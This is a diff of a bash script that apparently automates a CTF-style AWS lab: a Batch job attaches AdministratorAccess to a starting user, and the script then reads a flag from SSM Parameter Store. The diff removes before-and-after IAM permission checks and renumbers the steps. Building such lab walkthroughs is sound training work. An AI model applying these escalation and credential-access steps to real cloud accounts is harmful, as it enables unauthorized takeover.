@@ -229,17 +229,9 @@ else
 fi
 echo ""
 
-# [EXPLOIT] Step 5: Verify starting user lacks admin permissions
-echo -e "${YELLOW}Step 5: Verifying starting user does not have admin permissions${NC}"
-use_starting_creds
-export AWS_REGION=$AWS_REGION
-echo "Attempting to list IAM users (should fail)..."
-show_cmd "Attacker" "aws iam list-users --max-items 1"
-if aws iam list-users --max-items 1 &> /dev/null; then
-    echo -e "${RED}⚠ Unexpectedly have admin permissions already${NC}"
-else
-    echo -e "${GREEN}✓ Confirmed: Cannot list IAM users (as expected)${NC}"
-fi
+# [EXPLOIT] Step 5: Starting-principal limit already confirmed (Step 4 flag check)
+# (the old list-users negative test was removed; it no longer fails now that every
+#  starting principal has read-only IAM visibility via pl-recon-baseline)
 echo ""
 
 # [EXPLOIT] Step 6: Build ContainerOverrides and submit Batch job
@@ -361,25 +353,13 @@ echo -e "${YELLOW}Sleeping 30 seconds for IAM policy propagation after attachmen
 sleep 30
 echo -e "${GREEN}✓ IAM policy propagation complete${NC}\n"
 
-# [EXPLOIT] Step 10: Verify administrator access
-echo -e "${YELLOW}Step 10: Verifying administrator access${NC}"
-echo "Attempting to list IAM users (should succeed now)..."
-
-show_cmd "Attacker (now admin)" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}✗ Failed to list users — policy may not have propagated yet${NC}"
-    exit 1
-fi
 echo ""
 
-# [EXPLOIT] Step 11: Capture the CTF flag
+# [EXPLOIT] Step 10: Capture the CTF flag
 # The starting user now has AdministratorAccess attached (by the Batch container),
 # which grants ssm:GetParameter. SSM's auth cache can lag behind IAM policy
 # attachment; retry up to 5 times.
-echo -e "${YELLOW}Step 11: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 10: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_VALUE=""
 for attempt in 1 2 3 4 5; do
     show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name $FLAG_PARAM --query 'Parameter.Value' --output text --region $AWS_REGION"
